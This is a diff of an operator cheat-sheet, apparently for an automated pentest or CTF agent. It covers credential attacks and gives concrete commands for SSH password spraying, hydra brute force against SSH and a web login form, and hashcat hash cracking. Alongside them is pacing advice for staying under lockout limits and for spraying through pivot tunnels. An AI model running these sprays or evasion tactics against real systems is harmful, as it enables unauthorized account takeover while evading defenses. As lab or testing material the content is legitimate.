@@ -17,13 +17,14 @@ WORDLISTS (/usr/share/wordlists/)
 CREDENTIAL TESTING & HASHES
   python3 /opt/suisei-skills/password-spray-fuzz/scripts/cred_fuzz_gen.py --users admin,zhangsan --products dify,oa --tier 1k --out-passwords ./artifacts/pws.txt --out-pairs ./artifacts/spray_pairs.txt
   python3 /opt/suisei-skills/password-spray-fuzz/scripts/ssh_spray.py 10.0.0.5 --pairs ./artifacts/spray_pairs.txt [--stop-on-hit --out-hits ./artifacts/ssh_hits.txt]
-  - `ssh_spray.py` = standard SSH/SFTP spray executor: paramiko connection reused for 5 same-user `auth_password` calls (MaxAuthTries=6-safe), banner/EOF errors back off and re-enqueue the pair (never counted as wrong password), admin->root always sprayed first, `--threads 2` default (keep <= 2 behind PHP tunnels); `[SUMMARY] tested=N hits=M unanswered=K` — never record UNANSWERED pairs as eliminated.
-  - BEFORE full spray: probe the target's limits first (`time ssh-keyscan` for banner health, then a timed `head -n 24` sample slice); read `[SUMMARY] requeued/unanswered` + per-pair latency, adjust `--threads/--backoff/--auths-per-conn` per skill's signal->pacing table (caps: 4 direct / 2 relay); record the measured pace as `probe/cred/<service>`. 宁慢勿封.
+  - `ssh_spray.py` = SSH/SFTP spray: reuses paramiko conn for 5 auths (MaxAuthTries-safe), bounds auth wait via `--auth-timeout 15`, shares soft-error cooldown & trips `CIRCUIT_OPEN` on persistent congestion/unreachable (never counted as wrong password), admin->root first, `--threads 2` default (<=2 via relay).
+  - PIVOT/INTERNAL: generate pairs locally first via `cred_fuzz_gen.py` (keep challenge-prompt brands + discovered names; never hand-write tiny lists skipping `common-1k.txt`), then relay via `socat`/PHP + `ssh_spray.py` (`--threads <= 2`); NEVER run high-rps `curl_multi`/`hydra` floods inside a shared pivot container alongside a tunnel or burst `sshpass`.
+  - BEFORE full spray: probe the target's limits first (`time ssh-keyscan` + timed `head -n 24`), tune `--threads/--backoff/--auths-per-conn` (caps: 4 direct / 2 relay), record `probe/cred/<service>`. 宁慢勿封.
   hydra -L ./users.txt -P /usr/share/wordlists/passwords/common-100.txt -t 8 -f ssh://10.0.0.5:22
   hydra -C /usr/share/wordlists/default-creds/all.txt -t 8 -f ssh://10.0.0.5:22
   hydra -l admin -P /usr/share/wordlists/passwords/common-1k.txt -t 8 -f -s 8080 10.0.0.5 http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"
-  - `-C` excludes `-L`/`-P`; `http-post-form` takes 3 `:` parts `"/path:params:fail_text"` (check real fail text; HTTP 401 triggers Basic auth -> use `http-get` or match form); pass port via `-s <port>`, escape `:` as `\:`; set `-t <= 8`, `-f`, 1 service/run (add `-W` only if rate-limited); for HTTP/PHP-tunneled SSH use `background_process` relay + single-connection `paramiko`; known pair -> `sshpass`/`paramiko`.
-  - If <= 10 usernames are known (e.g. `ssh_users.txt`, employee list), test all of them (`-L ./users.txt`) rather than fixing on one hinted user; suppress failed attempts and print only hits + total count.
+  - `-C` excludes `-L`/`-P`; `http-post-form` takes 3 `:` parts `"/path:params:fail_text"` (check real fail text; 401=Basic auth); pass port via `-s <port>`, escape `:` as `\:`; set `-t <= 8`, `-f`, 1 service/run (`-W` if rate-limited); known pair -> `sshpass`/`paramiko`.
+  - If <= 10 usernames are known (e.g. `ssh_users.txt`, employee list), test all (`-L ./users.txt`) rather than one user; print only hits + total count.
   hashcat -m 0 ./hashes.txt /usr/share/wordlists/passwords/common-10k.txt --status --status-json   # --example-hashes for full table
   - Modes: 0=MD5 100=SHA1 500=md5crypt 1000=NTLM 1400=SHA2-256 1700=SHA1($pass$salt) 1800=SHA3-256 3200=bcrypt; record plaintext + wordlist.
 
